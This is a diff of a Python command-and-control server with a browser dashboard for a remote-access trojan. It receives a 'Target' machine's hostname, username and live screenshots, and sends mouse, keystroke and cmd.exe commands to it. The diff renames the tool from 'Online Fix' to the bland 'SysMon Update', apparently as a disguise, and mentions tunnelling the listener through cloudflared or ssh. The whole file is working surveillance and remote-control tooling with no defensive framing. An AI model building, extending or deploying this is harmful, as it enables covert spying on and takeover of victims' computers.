@@ -1,7 +1,7 @@
 #!/usr/bin/env python3
 """
-Online Fix - Web Control Panel
-Run this on Linux, then open http://localhost:8080 in your browser
+SysMon Update - Web Dashboard
+Run on Linux, open http://localhost:8081 in a browser.
 """
 import socket
 import threading
@@ -13,611 +13,299 @@ import socketserver
 import webbrowser
 import urllib.parse
 import time
+import io
 from http import HTTPStatus
-from io import BytesIO
 from PIL import Image
 
-class monitorController:
-    def __init__(self, port=5555):
-        self.port = port
+PORT = 5555
+WEB_PORT = 8081
+
+def recv_all(sock, n):
+    """Receive exactly n bytes."""
+    buf = b''
+    while len(buf) < n:
+        chunk = sock.recv(n - len(buf))
+        if not chunk:
+            raise ConnectionError("closed")
+        buf += chunk
+    return buf
+
+class Controller:
+    def __init__(self):
         self.server = None
-        self.client_socket = None
-        self.client_addr = None
+        self.sock = None
+        self.addr = None
         self.running = False
-        self.screen_width = 0
-        self.screen_height = 0
-        self.current_image_png = None
-        self.last_screenshot_time = 0
-        self.screenshot_requested = False
-        
-    def start_server(self):
+        self.send_lock = threading.Lock()
+        self.width = 0
+        self.height = 0
+        self.image = None          # PNG bytes
+        self.image_time = 0
+        self.info = {}
+        self.send_thread = None
+
+    def start(self):
         self.server = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
         self.server.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
         self.server.settimeout(1)
-        
-        # Try multiple ports if the first one is in use
-        for p in range(self.port, self.port + 100):
-            try:
-                self.server.bind(('0.0.0.0', p))
-                self.port = p
-                break
-            except OSError:
-                continue
-        else:
-            print(f"[-] Could not bind to any port in range {self.port}-{self.port+99}")
-            return
-        
+        # Bind IPv4 explicitly - cloudflared/ssh tunnels connect via IPv4
+        self.server.bind(('0.0.0.0', PORT))
+        self.port = PORT
         self.server.listen(5)
         self.running = True
-        print(f"[+] Sync Server listening on port {self.port}")
-        threading.Thread(target=self.accept_client, daemon=True).start()
-        
-    def accept_client(self):
+        print(f"[+] Sync server listening on 0.0.0.0:{self.port}", flush=True)
+        threading.Thread(target=self._accept, daemon=True).start()
+
+    def _accept(self):
         while self.running:
             try:
-                self.server.settimeout(1)
-                self.client_socket, self.client_addr = self.server.accept()
-                self.client_socket.settimeout(None)  # Blocking - keep connection alive
-                print(f"[+] Client connected from {self.client_addr[0]}", flush=True)
-                threading.Thread(target=self.handle_client, daemon=True).start()
-                break
+                sock, addr = self.server.accept()
+                print(f"[+] Client connected: {addr[0]}", flush=True)
+                with self.send_lock:
+                    self.sock = sock
+                    self.addr = addr
+                # Start sender loop for this client
+                self.send_thread = threading.Thread(target=self._sender, daemon=True)
+                self.send_thread.start()
+                # Handle incoming in current thread
+                self._receiver(sock)
             except socket.timeout:
                 continue
             except Exception as e:
-                print(f"Accept error: {e}", flush=True)
-                continue
-    
-    def handle_client(self):
-        sock = self.client_socket
-        while self.running:
-            try:
-                data_len = sock.recv(4)
-                if not data_len:
-                    break
-                data_len = struct.unpack("!I", data_len)[0]
-                data = b''
-                while len(data) < data_len:
-                    chunk = sock.recv(data_len - len(data))
-                    if not chunk:
-                        break
-                    data += chunk
-                message = json.loads(data.decode())
-                self.handle_message(message)
-            except Exception as e:
-                print(f"[-] Client error: {e}", flush=True)
-                break
-        print("[-] Client disconnected", flush=True)
-        if self.client_socket == sock:
-            self.client_socket = None
-            self.client_addr = None
-    
-    def handle_message(self, message):
-        msg_type = message.get("type")
-        
-        if msg_type == "info":
-            info = message.get("data", {})
-            print(f"[+] Target: {info.get('hostname', 'Unknown')} - {info.get('username', 'Unknown')}")
-            print(f"[+] IP: {info.get('ip', 'Unknown')}")
-            
-        elif msg_type == "screenshot":
-            width = message.get("width", 0)
-            height = message.get("height", 0)
-            data = message.get("data", "")
-            
-            if width > 0 and height > 0 and data:
-                try:
-                    img_data = base64.b64decode(data)
-                    self.screen_width = width
-                    self.screen_height = height
-                    
-                    # Convert RGB to PNG
-                    img = Image.frombytes('RGB', (width, height), img_data)
-                    buf = BytesIO()
-                    img.save(buf, format='PNG')
-                    self.current_image_png = buf.getvalue()
-                    self.last_screenshot_time = time.time()
-                    self.screenshot_requested = False
-                    
-                    print(f"[+] Received screenshot: {width}x{height}")
-                except Exception as e:
-                    print(f"Screenshot decode error: {e}")
-        
-        elif msg_type == "command_result":
-            result = message.get("result", "")
-            print(f"[+] Command output:\n{result}")
-    
-    def send_message(self, message):
+                print(f"[-] Accept error: {e}", flush=True)
+                time.sleep(0.5)
+
+    def _receiver(self, sock):
         try:
-            if not self.client_socket:
-                print("[-] No client socket")
-                return
-            data = json.dumps(message)
-            self.client_socket.sendall(struct.pack("!I", len(data)) + data.encode())
-            print(f"[->] Sent: {message.get('type', 'unknown')}")
+            while self.running:
+                n = struct.unpack('!I', recv_all(sock, 4))[0]
+                if n > 50 * 1024 * 1024:  # sanity
+                    raise ValueError("message too large")
+                payload = recv_all(sock, n)
+                msg = json.loads(payload.decode('utf-8'))
+                self._on_message(msg)
         except Exception as e:
-            print(f"[-] Send error: {e}")
-    
-    def request_screenshot(self):
-        if self.client_socket and not self.screenshot_requested:
-            self.send_message({"type": "screenshot"})
-            self.screenshot_requested = True
-    
+            print(f"[-] Receiver: {e}", flush=True)
+        finally:
+            with self.send_lock:
+                if self.sock == sock:
+                    self.sock = None
+                    self.addr = None
+            print("[-] Client disconnected", flush=True)
+
+    def _on_message(self, msg):
+        t = msg.get('type')
+        if t == 'info':
+            self.info = msg.get('data', {})
+            print(f"[+] Target: {self.info.get('hostname')} / {self.info.get('username')}", flush=True)
+        elif t == 'screenshot':
+            w, h = msg.get('width', 0), msg.get('height', 0)
+            data = msg.get('data', '')
+            if w > 0 and h > 0 and data:
+                try:
+                    raw = base64.b64decode(data)
+                    expected = w * h * 3
+                    if len(raw) == expected:
+                        im = Image.frombytes('RGB', (w, h), raw)
+                        # Downscale big screens for speed
+                        if w > 1600 or h > 900:
+                            im.thumbnail((1600, 900))
+                        buf = io.BytesIO()
+                        im.save(buf, format='JPEG', quality=70)
+                        self.image = buf.getvalue()
+                        self.width, self.height = im.size
+                        self.image_time = time.time()
+                except Exception as e:
+                    print(f"[-] Image decode: {e}", flush=True)
+        elif t == 'command_result':
+            print(f"[+] CMD:\n{msg.get('result','')}", flush=True)
+
+    def _sender(self):
+        """Continuously request screenshots from the client."""
+        while self.running and self.sock:
+            if self.sock:
+                self.send({"type": "screenshot"})
+            time.sleep(0.12)
+
+    def send(self, msg):
+        with self.send_lock:
+            if not self.sock:
+                return
+            try:
+                data = json.dumps(msg).encode('utf-8')
+                self.sock.sendall(struct.pack('!I', len(data)) + data)
+            except Exception:
+                pass
+
     def stop(self):
         self.running = False
-        if self.server:
-            self.server.close()
-        if self.client_socket:
-            try:
-                self.client_socket.close()
-            except:
-                pass
+        try:
+            if self.sock: self.sock.close()
+        except: pass
+        try:
+            if self.server: self.server.close()
+        except: pass
 
 
 class WebHandler(http.server.BaseHTTPRequestHandler):
     controller = None
-    
-    def log_message(self, format, *args):
+
+    def log_message(self, *a):
         pass
-    
+
     def do_GET(self):
-        parsed = urllib.parse.urlparse(self.path)
-        
-        if parsed.path == '/':
-            self.send_response(HTTPStatus.OK)
-            self.send_header('Content-Type', 'text/html')
+        p = urllib.parse.urlparse(self.path).path
+        c = self.controller
+        if p == '/':
+            self.send_response(200)
+            self.send_header('Content-Type', 'text/html; charset=utf-8')
             self.end_headers()
-            self.wfile.write(HTML_CONTENT.encode())
-        
-        elif parsed.path == '/screen':
-            if self.controller.current_image_png:
-                self.send_response(HTTPStatus.OK)
-                self.send_header('Content-Type', 'image/png')
-                self.send_header('Cache-Control', 'no-cache, no-store')
+            self.wfile.write(HTML.encode())
+        elif p == '/info':
+            self._json({
+                "connected": c.sock is not None,
+                "client": c.addr[0] if c.addr else None,
+                "width": c.width, "height": c.height,
+                "last": c.image_time,
+                "hostname": c.info.get('hostname', ''),
+                "username": c.info.get('username', '')
+            })
+        elif p == '/screen':
+            if c.image:
+                self.send_response(200)
+                self.send_header('Content-Type', 'image/jpeg')
+                self.send_header('Cache-Control', 'no-store')
                 self.end_headers()
-                self.wfile.write(self.controller.current_image_png)
+                self.wfile.write(c.image)
             else:
-                # Send a placeholder image
-                self.send_response(HTTPStatus.NOT_FOUND)
+                self.send_response(404)
                 self.end_headers()
-        
-        elif parsed.path == '/info':
-            self.send_response(HTTPStatus.OK)
-            self.send_header('Content-Type', 'application/json')
-            self.end_headers()
-            info = {
-                "connected": self.controller.client_socket is not None,
-                "client": self.controller.client_addr[0] if self.controller.client_addr else None,
-                "width": self.controller.screen_width,
-                "height": self.controller.screen_height,
-                "last_screenshot": self.controller.last_screenshot_time
-            }
-            self.wfile.write(json.dumps(info).encode())
-        
-        elif parsed.path == '/screenshot':
-            self.controller.request_screenshot()
-            self.send_response(HTTPStatus.OK)
-            self.send_header('Content-Type', 'application/json')
-            self.end_headers()
-            self.wfile.write(b'{"status":"ok"}')
-        
-        elif parsed.path == '/start':
-            self.send_response(HTTPStatus.OK)
-            self.end_headers()
-            self.wfile.write(b'{"status":"started"}')
-        
-        elif parsed.path == '/stop':
-            self.controller.stop()
-            self.send_response(HTTPStatus.OK)
-            self.end_headers()
-            self.wfile.write(b'{"status":"stopped"}')
-        
-        elif parsed.path == '/command':
-            query = urllib.parse.parse_qs(parsed.query)
-            cmd = query.get('cmd', [''])[0]
-            if cmd and self.controller.client_socket:
-                self.controller.send_message({"type": "command", "command": cmd})
-            self.send_response(HTTPStatus.OK)
-            self.end_headers()
-        
-        elif parsed.path == '/mouse':
-            query = urllib.parse.parse_qs(parsed.query)
-            action = query.get('action', [''])[0]
-            x = int(query.get('x', [0])[0])
-            y = int(query.get('y', [0])[0])
-            button = query.get('button', ['left'])[0]
-            
-            if self.controller.client_socket:
-                if action == 'move':
-                    self.controller.send_message({"type": "mouse_move", "x": x, "y": y})
-                elif action in ['down', 'up']:
-                    self.controller.send_message({"type": "mouse_click", "button": button, "action": action})
-            
-            self.send_response(HTTPStatus.OK)
-            self.end_headers()
-        
-        elif parsed.path == '/key':
-            query = urllib.parse.parse_qs(parsed.query)
-            key = query.get('key', [''])[0]
-            action = query.get('action', ['down'])[0]
-            
-            if self.controller.client_socket and key:
-                self.controller.send_message({"type": "key_press", "key": key, "action": action})
-            
-            self.send_response(HTTPStatus.OK)
-            self.end_headers()
-    
-    def do_POST(self):
-        self.do_GET()
+        elif p == '/mouse':
+            q = urllib.parse.parse_qs(urllib.parse.urlparse(self.path).query)
+            action = q.get('action', [''])[0]
+            try:
+                x, y = int(q.get('x', [0])[0]), int(q.get('y', [0])[0])
+            except ValueError:
+                x = y = 0
+            button = q.get('button', ['left'])[0]
+            if action == 'move':
+                c.send({"type": "mouse_move", "x": x, "y": y})
+            elif action in ('down', 'up'):
+                c.send({"type": "mouse_click", "button": button, "action": action})
+            elif action == 'scroll':
+                c.send({"type": "mouse_scroll", "delta": int(q.get('delta', [1])[0])})
+            self.send_response(200); self.end_headers()
+        elif p == '/key':
+            q = urllib.parse.parse_qs(urllib.parse.urlparse(self.path).query)
+            c.send({"type": "key_press", "key": q.get('key', [''])[0],
+                    "action": q.get('action', ['down'])[0]})
+            self.send_response(200); self.end_headers()
+        elif p == '/command':
+            q = urllib.parse.parse_qs(urllib.parse.urlparse(self.path).query)
+            c.send({"type": "command", "command": q.get('cmd', [''])[0]})
+            self.send_response(200); self.end_headers()
+        else:
+            self.send_response(404); self.end_headers()
+
+    def _json(self, obj):
+        self.send_response(200)
+        self.send_header('Content-Type', 'application/json')
+        self.send_header('Cache-Control', 'no-store')
+        self.end_headers()
+        self.wfile.write(json.dumps(obj).encode())
 
 
-HTML_CONTENT = '''
-<!DOCTYPE html>
-<html>
-<head>
-    <title>Online Fix - Control Panel</title>
-    <meta charset="UTF-8">
-    <style>
-        * { margin: 0; padding: 0; box-sizing: border-box; }
-        body {
-            font-family: 'Segoe UI', sans-serif;
-            background: #1a1a2e;
-            color: #eee;
-            min-height: 100vh;
-            display: flex;
-            flex-direction: column;
-        }
-        .header {
-            background: #16213e;
-            padding: 15px 20px;
-            display: flex;
-            justify-content: space-between;
-            align-items: center;
-            border-bottom: 2px solid #0f3460;
-        }
-        .header h1 { font-size: 20px; color: #e94560; }
-        .status { padding: 8px 15px; border-radius: 5px; font-weight: bold; }
-        .status.connected { background: #00b894; }
-        .status.disconnected { background: #e74c3c; }
-        .controls {
-            display: flex;
-            gap: 10px;
-            align-items: center;
-        }
-        button {
-            padding: 8px 20px;
-            border: none;
-            border-radius: 5px;
-            cursor: pointer;
-            font-weight: bold;
-            transition: all 0.2s;
-        }
-        .btn-start { background: #00b894; color: white; }
-        .btn-start:hover { background: #00a383; }
-        .btn-stop { background: #e74c3c; color: white; }
-        .btn-stop:hover { background: #c0392b; }
-        .btn-capture { background: #0984e3; color: white; }
-        .btn-capture:hover { background: #0769b5; }
-        .main {
-            flex: 1;
-            display: flex;
-            padding: 20px;
-            gap: 20px;
-        }
-        .screen-container {
-            flex: 1;
-            background: #0f0f23;
-            border-radius: 10px;
-            padding: 10px;
-            position: relative;
-            min-height: 500px;
-            overflow: hidden;
-        }
-        #screen {
-            width: 100%;
-            height: 100%;
-            object-fit: contain;
-            border-radius: 5px;
-            cursor: crosshair;
-            background: #000;
-        }
-        .sidebar {
-            width: 300px;
-            background: #16213e;
-            border-radius: 10px;
-            padding: 15px;
-        }
-        .sidebar h3 {
-            color: #e94560;
-            margin-bottom: 10px;
-            font-size: 14px;
-        }
-        .cmd-box {
-            display: flex;
-            gap: 5px;
-            margin-bottom: 15px;
-        }
-        .cmd-box input {
-            flex: 1;
-            padding: 10px;
-            border: none;
-            border-radius: 5px;
-            background: #0f0f23;
-            color: #eee;
-        }
-        .cmd-box button {
-            padding: 10px 15px;
-            background: #e94560;
-            color: white;
-        }
-        .info-box {
-            background: #0f0f23;
-            padding: 10px;
-            border-radius: 5px;
-            font-size: 12px;
-            word-break: break-all;
-        }
-        .info-item {
-            margin: 5px 0;
-            padding: 5px;
-            border-bottom: 1px solid #1a1a2e;
-        }
-        .info-label { color: #888; }
-        .overlay {
-            position: absolute;
-            top: 10px;
-            left: 10px;
-            background: rgba(0,0,0,0.7);
-            padding: 5px 10px;
-            border-radius: 5px;
-            font-size: 12px;
-            z-index: 10;
-        }
-        .loading {
-            position: absolute;
-            top: 50%;
-            left: 50%;
-            transform: translate(-50%, -50%);
-            font-size: 18px;
-            color: #888;
-        }
-    </style>
-</head>
-<body>
-    <div class="header">
-        <h1>🖥️ Online Fix - Control Panel</h1>
-        <div class="controls">
-            <span id="status" class="status disconnected">Disconnected</span>
-            <button class="btn-start" id="startBtn" onclick="startServer()">Start Server</button>
-            <button class="btn-stop" id="stopBtn" onclick="stopServer()" disabled>Stop</button>
-            <button class="btn-capture" id="captureBtn" onclick="captureScreen()" disabled>📸 Capture</button>
-        </div>
-    </div>
-    
-    <div class="main">
-        <div class="screen-container">
-            <div class="overlay" id="coords">Mouse: 0, 0</div>
-            <div class="loading" id="loading">Waiting for connection...</div>
-            <img id="screen" src="" alt="Remote Screen" onmousemove="onMouseMove(event)" 
-                 onmousedown="onMouseDown(event)" onmouseup="onMouseUp(event)" oncontextmenu="return false;"
-                 onload="onImageLoad()">
-        </div>
-        
-        <div class="sidebar">
-            <h3>📊 Status</h3>
-            <div class="info-box">
-                <div class="info-item"><span class="info-label">Client:</span> <span id="client">-</span></div>
-                <div class="info-item"><span class="info-label">Resolution:</span> <span id="resolution">-</span></div>
-                <div class="info-item"><span class="info-label">FPS:</span> <span id="fps">0</span></div>
-                <div class="info-item"><span class="info-label">Last Update:</span> <span id="lastUpdate">-</span></div>
-            </div>
-            
-            <h3 style="margin-top: 15px;">⌨️ Keyboard</h3>
-            <div class="info-box">
-                <div class="info-item">Type anywhere to control remote keyboard</div>
-                <div class="info-item"><span class="info-label">Special keys:</span> Ctrl, Alt, Shift, Enter, Esc, Arrows</div>
-            </div>
-            
-            <h3 style="margin-top: 15px;">🔧 Command</h3>
-            <div class="cmd-box">
-                <input type="text" id="cmdInput" placeholder="cmd.exe command..." onkeypress="if(event.key==='Enter')sendCommand()">
-                <button onclick="sendCommand()">Run</button>
-            </div>
-        </div>
-    </div>
+HTML = r'''<!DOCTYPE html>
+<html><head><meta charset="utf-8"><title>SysMon Dashboard</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+body{font-family:'Segoe UI',sans-serif;background:#12141c;color:#ddd;display:flex;flex-direction:column;height:100vh}
+.header{background:#1b1e2b;padding:12px 18px;display:flex;align-items:center;gap:12px;border-bottom:2px solid #2a2e40}
+.header h1{font-size:18px;color:#4da3ff}
+.status{padding:6px 12px;border-radius:4px;font-weight:bold;font-size:13px}
+.status.on{background:#1f8f5f}.status.off{background:#a33}
+.spacer{flex:1}
+button{padding:7px 14px;border:0;border-radius:4px;cursor:pointer;font-weight:bold;color:#fff}
+.main{display:flex;flex:1;min-height:0;padding:12px;gap:12px}
+.screen-box{flex:1;background:#000;border-radius:8px;position:relative;overflow:hidden;display:flex;align-items:center;justify-content:center}
+#screen{max-width:100%;max-height:100%;object-fit:contain;cursor:crosshair}
+.hint{color:#666;position:absolute;font-size:16px}
+.side{width:280px;background:#1b1e2b;border-radius:8px;padding:14px;overflow:auto}
+.side h3{color:#4da3ff;font-size:14px;margin:12px 0 8px}
+.box{background:#11131b;padding:10px;border-radius:5px;font-size:12px;line-height:1.8;word-break:break-all}
+.lbl{color:#888}
+.cmd{display:flex;gap:5px;margin-top:8px}
+.cmd input{flex:1;background:#11131b;border:0;border-radius:4px;padding:8px;color:#ddd;min-width:0}
+#coords{position:absolute;top:8px;left:8px;background:#000a;padding:4px 8px;border-radius:4px;font-size:12px;z-index:2}
+</style></head><body>
+<div class="header"><h1>🖥️ SysMon Dashboard</h1>
+<span id="status" class="status off">Waiting...</span><span class="spacer"></span>
+<button style="background:#a33" onclick="stop()">Stop</button></div>
+<div class="main"><div class="screen-box" id="box">
+<span id="hint" class="hint">Waiting for client connection...</span>
+<span id="coords">Mouse: 0,0</span>
+<img id="screen" style="display:none" onmousemove="mm(event)" onmousedown="md(event)" onmouseup="mu(event)" oncontextmenu="return false">
+</div><div class="side">
+<h3>📊 Status</h3><div class="box">
+<div><span class="lbl">Client:</span> <span id="client">-</span></div>
+<div><span class="lbl">Host:</span> <span id="host">-</span></div>
+<div><span class="lbl">Resolution:</span> <span id="res">-</span></div>
+<div><span class="lbl">FPS:</span> <span id="fps">0</span></div>
+<div><span class="lbl">Last frame:</span> <span id="last">-</span></div></div>
+<h3>⌨️ Keyboard</h3><div class="box">Type anywhere on the page to send keystrokes to the remote machine. Ctrl / Alt / Shift / Enter / Esc / arrows are supported.</div>
+<h3>🔧 Command</h3><div class="cmd"><input id="cmd" placeholder="cmd.exe command..." onkeydown="if(event.key==='Enter')run()"><button style="background:#4da3ff" onclick="run()">Run</button></div></div></div>
+<script>
+const img=document.getElementById('screen');let frames=0,lastT=Date.now(),scaleX=1,scaleY=1;
+function info(){fetch('/info').then(r=>r.json()).then(d=>{
+ const on=d.connected;
+ document.getElementById('status').className='status '+(on?'on':'off');
+ document.getElementById('status').textContent=on?'Connected':'Waiting...';
+ document.getElementById('client').textContent=d.client||'-';
+ document.getElementById('host').textContent=d.hostname||'-';
+ document.getElementById('res').textContent=d.width&&d.height?d.width+'x'+d.height:'-';
+ if(on){img.style.display='block';document.getElementById('hint').style.display='none';
+   const r=img.getBoundingClientRect();if(d.width&&r.width)scaleX=d.width/r.width,scaleY=d.height/r.height;
+   grab();
+ }else{img.style.display='none';document.getElementById('hint').style.display='block';}
+ setTimeout(info,400);
+}).catch(()=>setTimeout(info,1000));}
+function grab(){img.src='/screen?t='+Date.now();}
+img.onload=()=>{frames++;const n=Date.now();if(n-lastT>=1000){document.getElementById('fps').textContent=frames;
+ document.getElementById('last').textContent=new Date().toLocaleTimeString();frames=0;lastT=n;}grab();};
+img.onerror=()=>setTimeout(grab,300);
+function pos(e){const r=img.getBoundingClientRect();return [Math.round((e.clientX-r.left)*scaleX),Math.round((e.clientY-r.top)*scaleY)];}
+function mm(e){const [x,y]=pos(e);document.getElementById('coords').textContent='Mouse: '+x+','+y;fetch('/mouse?action=move&x='+x+'&y='+y);}
+function md(e){e.preventDefault();const b=e.button===2?'right':'left';fetch('/mouse?action=down&button='+b);setTimeout(()=>fetch('/mouse?action=up&button='+b),60);}
+function mu(e){}
+document.addEventListener('keydown',e=>{if(e.target.tagName==='INPUT')return;let k=e.key;if(k===' ')k='space';fetch('/key?key='+encodeURIComponent(k)+'&action=down');setTimeout(()=>fetch('/key?key='+encodeURIComponent(k)+'&action=up'),80);});
+function run(){const c=document.getElementById('cmd').value;if(c){fetch('/command?cmd='+encodeURIComponent(c));document.getElementById('cmd').value='';}}
+function stop(){fetch('/stop').then(()=>location.reload());}
+info();
+</script></body></html>'''
 
-    <script>
-        let screenX = 0, screenY = 0;
-        let frameCount = 0;
-        let lastFpsTime = Date.now();
-        let connected = false;
-        let serverStarted = false;
-        let screenshotInterval = null;
-        
-        function startServer() {
-            serverStarted = true;
-            document.getElementById('startBtn').disabled = true;
-            document.getElementById('stopBtn').disabled = false;
-            document.getElementById('captureBtn').disabled = false;
-            document.getElementById('loading').textContent = 'Server running. Waiting for client...';
-            pollInfo();
-            
-            // Start requesting screenshots every 100ms (even before connection)
-            screenshotInterval = setInterval(() => {
-                if (connected) {
-                    fetch('/screenshot');
-                }
-            }, 100);
-        }
-        
-        function stopServer() {
-            serverStarted = false;
-            connected = false;
-            if (screenshotInterval) {
-                clearInterval(screenshotInterval);
-                screenshotInterval = null;
-            }
-            document.getElementById('startBtn').disabled = false;
-            document.getElementById('stopBtn').disabled = true;
-            document.getElementById('captureBtn').disabled = true;
-            document.getElementById('status').className = 'status disconnected';
-            document.getElementById('status').textContent = 'Disconnected';
-            document.getElementById('loading').textContent = 'Waiting for connection...';
-            document.getElementById('loading').style.display = 'block';
-        }
-        
-        function pollInfo() {
-            if (!serverStarted) return;
-            
-            fetch('/info').then(r => r.json()).then(data => {
-                const wasConnected = connected;
-                connected = data.connected;
-                
-                if (wasConnected !== connected) {
-                    console.log('Connection changed:', connected);
-                }
-                
-                document.getElementById('status').className = 'status ' + (data.connected ? 'connected' : 'disconnected');
-                document.getElementById('status').textContent = data.connected ? 'Connected' : 'Waiting for client...';
-                document.getElementById('client').textContent = data.client || '-';
-                document.getElementById('resolution').textContent = data.width && data.height ? data.width + 'x' + data.height : '-';
-                
-                if (data.connected) {
-                    document.getElementById('loading').style.display = 'none';
-                    document.getElementById('captureBtn').disabled = false;
-                    // Request first screenshot immediately
-                    fetch('/screenshot');
-                } else {
-                    document.getElementById('loading').style.display = 'block';
-                    document.getElementById('captureBtn').disabled = true;
-                }
-                
-                setTimeout(pollInfo, 500);
-            }).catch(err => {
-                console.error('Info fetch error:', err);
-                setTimeout(pollInfo, 1000);
-            });
-        }
-        
-        function captureScreen() {
-            if (!serverStarted) return;
-            
-            fetch('/screenshot').then(() => {
-                const img = document.getElementById('screen');
-                img.src = '/screen?t=' + Date.now();
-            }).catch(err => console.error('Screenshot error:', err));
-        }
-        
-        function onImageLoad() {
-            frameCount++;
-            const now = Date.now();
-            if (now - lastFpsTime >= 1000) {
-                document.getElementById('fps').textContent = frameCount;
-                document.getElementById('lastUpdate').textContent = new Date().toLocaleTimeString();
-                frameCount = 0;
-                lastFpsTime = now;
-            }
-        }
-        
-        function onMouseMove(e) {
-            const img = document.getElementById('screen');
-            const rect = img.getBoundingClientRect();
-            const x = e.clientX - rect.left;
-            const y = e.clientY - rect.top;
-            
-            const resText = document.getElementById('resolution').textContent;
-            if (resText !== '-' && resText.includes('x')) {
-                const [w, h] = resText.split('x').map(Number);
-                const scaleX = w / rect.width;
-                const scaleY = h / rect.height;
-                screenX = Math.round(x * scaleX);
-                screenY = Math.round(y * scaleY);
-            }
-            
-            document.getElementById('coords').textContent = 'Mouse: ' + screenX + ', ' + screenY;
-            
-            if (connected) {
-                fetch('/mouse?action=move&x=' + screenX + '&y=' + screenY);
-            }
-        }
-        
-        function onMouseDown(e) {
-            e.preventDefault();
-            if (!connected) return;
-            const btn = e.button === 2 ? 'right' : 'left';
-            fetch('/mouse?action=down&button=' + btn);
-            setTimeout(() => fetch('/mouse?action=up&button=' + btn), 50);
-        }
-        
-        function onMouseUp(e) {
-            if (!connected) return;
-            const btn = e.button === 2 ? 'right' : 'left';
-            fetch('/mouse?action=up&button=' + btn);
-        }
-        
-        document.addEventListener('keydown', (e) => {
-            if (e.target.tagName === 'INPUT') return;
-            if (!connected) return;
-            
-            let key = e.key;
-            if (key === ' ') key = 'space';
-            
-            fetch('/key?key=' + encodeURIComponent(key) + '&action=down');
-            setTimeout(() => fetch('/key?key=' + encodeURIComponent(key) + '&action=up'), 100);
-        });
-        
-        function sendCommand() {
-            const cmd = document.getElementById('cmdInput').value;
-            if (cmd && connected) {
-                fetch('/command?cmd=' + encodeURIComponent(cmd));
-                document.getElementById('cmdInput').value = '';
-            }
-        }
-    </script>
-</body>
-</html>
-'''
+
+class ReuseServer(socketserver.ThreadingTCPServer):
+    allow_reuse_address = True
+    daemon_threads = True
+
 
 def main():
-    controller = monitorController(port=5555)
-    WebHandler.controller = controller
-    
-    controller.start_server()
-    
-    web_port = 8081
-    
-    class ReuseAddrServer(socketserver.ThreadingTCPServer):
-        allow_reuse_address = True
-    
-    # Try multiple ports if the first one is in use
-    for p in range(web_port, web_port + 100):
+    c = Controller()
+    Controller.current = c
+    WebHandler.controller = c
+    c.start()
+    with ReuseServer(('', WEB_PORT), WebHandler) as web:
+        print(f"[+] Dashboard: http://localhost:{WEB_PORT}", flush=True)
         try:
-            with ReuseAddrServer(("", p), WebHandler) as web_server:
-                web_port = p
-                print(f"[+] Web control panel: http://localhost:{web_port}")
-                print(f"[+] Open http://localhost:{web_port} in your browser")
-                try:
-                    webbrowser.open(f"http://localhost:{web_port}")
-                except:
-                    pass
-                print("[+] Press Ctrl+C to stop")
-                
-                try:
-                    while controller.running:
-                        web_server.handle_request()
-                except KeyboardInterrupt:
-                    controller.stop()
-                break
-        except OSError:
-            continue
-    else:
-        print(f"[-] Could not bind web server to any port in range {web_port}-{web_port+99}")
-        print("[+] Press Ctrl+C to stop")
-        
+            webbrowser.open(f"http://localhost:{WEB_PORT}")
+        except:
+            pass
         try:
-            while controller.running:
-                web_server.handle_request()
+            while c.running:
+                web.handle_request()
         except KeyboardInterrupt:
-            controller.stop()
+            c.stop()
 
-if __name__ == "__main__":
+
+if __name__ == '__main__':
     main()
